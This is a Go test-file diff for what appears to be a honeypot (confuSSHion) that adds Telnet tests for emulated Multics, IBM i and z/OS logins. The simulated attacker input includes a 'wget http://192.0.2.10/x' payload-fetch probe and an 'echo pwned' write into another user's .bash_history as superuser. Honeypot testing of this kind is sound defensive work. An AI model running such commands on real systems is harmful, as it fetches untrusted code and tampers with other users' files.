@@ -8,6 +8,7 @@ import (
 	"io/fs"
 	"net"
 	"strings"
+	"sync"
 	"testing"
 	"time"
 
@@ -24,6 +25,7 @@ import (
 	"github.com/tstromberg/confuSSHion/pkg/env/hisilicon"
 	"github.com/tstromberg/confuSSHion/pkg/env/hurd"
 	"github.com/tstromberg/confuSSHion/pkg/env/inferno"
+	"github.com/tstromberg/confuSSHion/pkg/env/multics"
 	"github.com/tstromberg/confuSSHion/pkg/env/netbsdvax"
 	"github.com/tstromberg/confuSSHion/pkg/env/netlinkgpon"
 	"github.com/tstromberg/confuSSHion/pkg/env/openbsdarm64"
@@ -31,6 +33,7 @@ import (
 	"github.com/tstromberg/confuSSHion/pkg/env/opensuse"
 	"github.com/tstromberg/confuSSHion/pkg/env/openvms"
 	"github.com/tstromberg/confuSSHion/pkg/env/openwrt"
+	"github.com/tstromberg/confuSSHion/pkg/env/os400"
 	"github.com/tstromberg/confuSSHion/pkg/env/plan9"
 	"github.com/tstromberg/confuSSHion/pkg/env/raspios"
 	"github.com/tstromberg/confuSSHion/pkg/env/redstar"
@@ -39,6 +42,7 @@ import (
 	"github.com/tstromberg/confuSSHion/pkg/env/ultrix"
 	"github.com/tstromberg/confuSSHion/pkg/env/unixware"
 	"github.com/tstromberg/confuSSHion/pkg/env/windows11"
+	"github.com/tstromberg/confuSSHion/pkg/env/zos"
 	"github.com/tstromberg/confuSSHion/pkg/store"
 	"github.com/tstromberg/confuSSHion/pkg/telnet"
 	"github.com/tstromberg/confuSSHion/pkg/vfs"
@@ -641,4 +645,308 @@ func TestTelnetRecordsBannerRequestRecord(t *testing.T) {
 	if rec.Protocol != "telnet" || rec.Method != "BANNER" || !strings.Contains(rec.Target, "AIX Version 7") {
 		t.Errorf("unexpected telnet banner record: %+v", rec)
 	}
+}
+
+// signOnPersona is OpenWrt with a Telnet server of its own: a sign-on dialog
+// that resolves "login Person" to an account, and a menu that can start the
+// persona's shell.
+type signOnPersona struct {
+	*openwrt.Env
+}
+
+func (signOnPersona) TelnetSignOn(_ context.Context, t env.TelnetTerminal, check func(user, password string) bool) (user, password string, ok bool) {
+	for {
+		_, _ = io.WriteString(t, "SIGN ON\r\nRequest: ") //nolint:errcheck // test dialog
+		line, err := t.ReadLine(256, true)
+		if err != nil {
+			return "", "", false
+		}
+		fields := strings.Fields(line)
+		if len(fields) != 2 || fields[0] != "login" {
+			_, _ = io.WriteString(t, "Unknown request.\r\n") //nolint:errcheck // test dialog
+			continue
+		}
+		_, _ = io.WriteString(t, "Password: ") //nolint:errcheck // test dialog
+		pw, err := t.ReadLine(256, false)
+		if err != nil {
+			return "", "", false
+		}
+		name := strings.ToLower(fields[1])
+		if check(name, pw) {
+			return name, pw, true
+		}
+		_, _ = io.WriteString(t, "FAILED\r\n") //nolint:errcheck // test dialog
+	}
+}
+
+func (signOnPersona) RunTelnet(ctx context.Context, s env.TelnetSession) int {
+	for {
+		_, _ = io.WriteString(s.Term, "MENU> ") //nolint:errcheck // test dialog
+		line, err := s.Term.ReadLine(256, true)
+		if err != nil {
+			return 1
+		}
+		s.OnStart(line)
+		switch line {
+		case "shell":
+			s.OnCmd(line, "", s.Shell(ctx))
+		case "quit":
+			s.OnCmd(line, "", 0)
+			return 0
+		default:
+			s.OnCmd(line, "", 1)
+		}
+	}
+}
+
+// TestTelnetPersonaSignOnAndProgram checks that a persona's own sign-on dialog
+// is pinned and recorded under the account name it resolves, and that its
+// program can start a fresh shell more than once.
+func TestTelnetPersonaSignOnAndProgram(t *testing.T) {
+	ctx := context.Background()
+	st, err := store.Open(ctx, "")
+	if err != nil {
+		t.Fatalf("open store: %v", err)
+	}
+	mustCloseCloser(t, st)
+	owEnv, err := openwrt.New(nil, openwrt.Config{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	h := New(Config{Store: st, Env: signOnPersona{owEnv}, AuthBehavior: AuthSecond, AuthRejectFirst: 1})
+
+	srvConn, cliConn := newTelnetPipe("203.0.113.77")
+	mustCloseCloser(t, cliConn)
+	done := make(chan error, 1)
+	go func() { done <- h.HandleTelnetConn(ctx, srvConn) }()
+
+	readUntil(t, cliConn, "Request: ")
+	mustWriteStr(t, cliConn, "help\r\n")
+	readUntil(t, cliConn, "Unknown request.")
+	for _, pw := range []string{"first", "second"} {
+		readUntil(t, cliConn, "Request: ")
+		mustWriteStr(t, cliConn, "login Bob\r\n")
+		readUntil(t, cliConn, "Password: ")
+		mustWriteStr(t, cliConn, pw+"\r\n")
+	}
+	readUntil(t, cliConn, "MENU> ")
+	for range 2 { // each shell is new: the first one's exit does not end the second
+		mustWriteStr(t, cliConn, "shell\r\n")
+		readUntil(t, cliConn, "bob@OpenWrt")
+		mustWriteStr(t, cliConn, "whoami; exit\r\n")
+		readUntil(t, cliConn, "MENU> ")
+	}
+	mustWriteStr(t, cliConn, "quit\r\n")
+	if _, err := io.ReadAll(cliConn); err != nil {
+		t.Fatalf("read session output: %v", err)
+	}
+	if err := <-done; err != nil {
+		t.Fatalf("HandleTelnetConn: %v", err)
+	}
+
+	attempts, err := st.ListAuthAttemptsAfter(ctx, 0, 10)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(attempts) != 2 {
+		t.Fatalf("auth attempts = %+v, want 2", attempts)
+	}
+	for i, want := range []bool{false, true} {
+		if a := attempts[i]; a.User != "bob" || a.Method != "telnet" || a.Accepted != want {
+			t.Errorf("attempt %d = user %q method %q accepted %t, want bob telnet %t", i, a.User, a.Method, a.Accepted, want)
+		}
+	}
+}
+
+// screenReader drains a full-screen Telnet client's output in the background,
+// since net.Pipe blocks a server that draws more than the test has read.
+type screenReader struct {
+	mu   sync.Mutex
+	buf  bytes.Buffer
+	done chan struct{}
+}
+
+func newScreenReader(conn net.Conn) *screenReader {
+	r := &screenReader{done: make(chan struct{})}
+	go func() {
+		defer close(r.done)
+		b := make([]byte, 4096)
+		for {
+			n, err := conn.Read(b)
+			r.mu.Lock()
+			r.buf.Write(b[:n])
+			r.mu.Unlock()
+			if err != nil {
+				return
+			}
+		}
+	}()
+	return r
+}
+
+// waitFor returns everything read once substr appears after offset from.
+func (r *screenReader) waitFor(t *testing.T, from int, substr string) (seen string, next int) {
+	t.Helper()
+	deadline := time.Now().Add(5 * time.Second)
+	for time.Now().Before(deadline) {
+		r.mu.Lock()
+		all := r.buf.String()
+		r.mu.Unlock()
+		if i := strings.Index(all[from:], substr); i >= 0 {
+			return all[from:], from + i + len(substr)
+		}
+		time.Sleep(5 * time.Millisecond)
+	}
+	r.mu.Lock()
+	defer r.mu.Unlock()
+	t.Fatalf("waitFor(%q) timed out after %q", substr, r.buf.String()[from:])
+	return "", from
+}
+
+// TestTelnetIBMiSignOnQP2TERMAsSuperuser signs on to IBM i through the 5250
+// sign-on screen, starts a PASE shell from the main menu, and checks that
+// QSECOFR, UID 0 under another name, may write another user's file.
+func TestTelnetIBMiSignOnQP2TERMAsSuperuser(t *testing.T) {
+	ctx := context.Background()
+	st, err := store.Open(ctx, "")
+	if err != nil {
+		t.Fatalf("open store: %v", err)
+	}
+	mustCloseCloser(t, st)
+	ibmi, err := os400.New(nil, os400.Config{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	h := New(Config{Store: st, Env: ibmi, AuthBehavior: AuthFirst})
+
+	srvConn, cliConn := newTelnetPipe("203.0.113.90")
+	mustCloseCloser(t, cliConn)
+	done := make(chan error, 1)
+	go func() { done <- h.HandleTelnetConn(ctx, srvConn) }()
+	scr := newScreenReader(cliConn)
+
+	_, at := scr.waitFor(t, 0, "Sign On")
+	mustWriteStr(t, cliConn, "qsecofr\r\nS3cret!\r\n")
+	_, at = scr.waitFor(t, at, "Sign-on Information")
+	mustWriteStr(t, cliConn, "\r\x00") // Enter, as a character-mode client sends it
+	_, at = scr.waitFor(t, at, "===>")
+	mustWriteStr(t, cliConn, "CALL QP2TERM\r\x00")
+	_, at = scr.waitFor(t, at, "-bash-5.2# ")
+	mustWriteStr(t, cliConn, "echo pwned >> /home/RPATEL/.bash_history; tail -1 /home/RPATEL/.bash_history; id; exit\r\x00")
+	out, at := scr.waitFor(t, at, "===>")
+	for _, want := range []string{"pwned", "uid=0(qsecofr)"} {
+		if !strings.Contains(out, want) {
+			t.Errorf("QP2TERM output lacks %q: %q", want, out)
+		}
+	}
+	if strings.Contains(out, "Permission denied") {
+		t.Errorf("QSECOFR was refused: %q", out)
+	}
+	_ = at
+	mustWriteStr(t, cliConn, "90\r\x00")
+	if err := <-done; err != nil {
+		t.Fatalf("HandleTelnetConn: %v", err)
+	}
+	<-scr.done
+	attempts, err := st.ListAuthAttemptsAfter(ctx, 0, 10)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(attempts) != 1 || attempts[0].User != "qsecofr" || !attempts[0].Accepted {
+		t.Errorf("auth attempts = %+v, want one accepted for qsecofr", attempts)
+	}
+}
+
+// TestTelnetMulticsAnsweringService logs in to Multics through its answering
+// service: a pre-login request, the Person Project login line, one wrong
+// password, and a command after login, all recorded under the Person name.
+func TestTelnetMulticsAnsweringService(t *testing.T) {
+	ctx := context.Background()
+	st, err := store.Open(ctx, "")
+	if err != nil {
+		t.Fatalf("open store: %v", err)
+	}
+	mustCloseCloser(t, st)
+	mx, err := multics.New(nil, multics.Config{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	h := New(Config{Store: st, Env: mx, AuthBehavior: AuthSecond, AuthRejectFirst: 1})
+
+	srvConn, cliConn := newTelnetPipe("203.0.113.91")
+	mustCloseCloser(t, cliConn)
+	done := make(chan error, 1)
+	go func() { done <- h.HandleTelnetConn(ctx, srvConn) }()
+	scr := newScreenReader(cliConn)
+
+	_, at := scr.waitFor(t, 0, "HSLA Port (")
+	mustWriteStr(t, cliConn, "\r\n") // the first free line, as DPS8M picks
+	_, at = scr.waitFor(t, at, "Attached to line a.h")
+	_, at = scr.waitFor(t, at, "Multics MR12.8")
+	mustWriteStr(t, cliConn, "uname -a\r\n")
+	_, at = scr.waitFor(t, at, `Incorrect login word "uname".`)
+	for _, pw := range []string{"guess1", "s3cret"} {
+		mustWriteStr(t, cliConn, "login Hollis SysAdmin\r\n")
+		_, at = scr.waitFor(t, at, "Password:")
+		mustWriteStr(t, cliConn, pw+"\r\n")
+	}
+	_, at = scr.waitFor(t, at, "Hollis.SysAdmin logged in")
+	mustWriteStr(t, cliConn, "print_wdir\r\n")
+	out, _ := scr.waitFor(t, at, ">user_dir_dir>SysAdmin>Hollis")
+	if strings.Count(out, "Multics MR12.8:") > 0 {
+		t.Errorf("greeting repeated after login: %q", out)
+	}
+	mustWriteStr(t, cliConn, "logout\r\n")
+	if err := <-done; err != nil {
+		t.Fatalf("HandleTelnetConn: %v", err)
+	}
+	<-scr.done
+	attempts, err := st.ListAuthAttemptsAfter(ctx, 0, 10)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(attempts) != 2 {
+		t.Fatalf("auth attempts = %+v, want 2", attempts)
+	}
+	for i, want := range []bool{false, true} {
+		if a := attempts[i]; a.User != "Hollis" || a.Accepted != want {
+			t.Errorf("attempt %d = %q accepted %t, want Hollis %t", i, a.User, a.Accepted, want)
+		}
+	}
+}
+
+// TestTelnetZOSOtelnetd logs in through z/OS UNIX otelnetd's prompts and runs
+// a Linux probe in the shell it starts.
+func TestTelnetZOSOtelnetd(t *testing.T) {
+	ctx := context.Background()
+	st, err := store.Open(ctx, "")
+	if err != nil {
+		t.Fatalf("open store: %v", err)
+	}
+	mustCloseCloser(t, st)
+	z, err := zos.New(nil, zos.Config{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	h := New(Config{Store: st, Env: z, AuthBehavior: AuthFirst})
+
+	srvConn, cliConn := newTelnetPipe("203.0.113.92")
+	mustCloseCloser(t, cliConn)
+	done := make(chan error, 1)
+	go func() { done <- h.HandleTelnetConn(ctx, srvConn) }()
+	scr := newScreenReader(cliConn)
+
+	_, at := scr.waitFor(t, 0, "EZYTE27I login: ")
+	mustWriteStr(t, cliConn, "kmorgan\r\n")
+	_, at = scr.waitFor(t, at, "EZYTE28I kmorgan Password:")
+	mustWriteStr(t, cliConn, "Sys4Prog\r\n")
+	_, at = scr.waitFor(t, at, "KMORGAN:/u/kmorgan: >")
+	mustWriteStr(t, cliConn, "wget http://192.0.2.10/x; exit\r\n")
+	if out, _ := scr.waitFor(t, at, "FSUM7351 not found"); !strings.Contains(out, "sh: wget: FSUM7351 not found") {
+		t.Errorf("probe output = %q", out)
+	}
+	if err := <-done; err != nil {
+		t.Fatalf("HandleTelnetConn: %v", err)
+	}
+	<-scr.done
 }
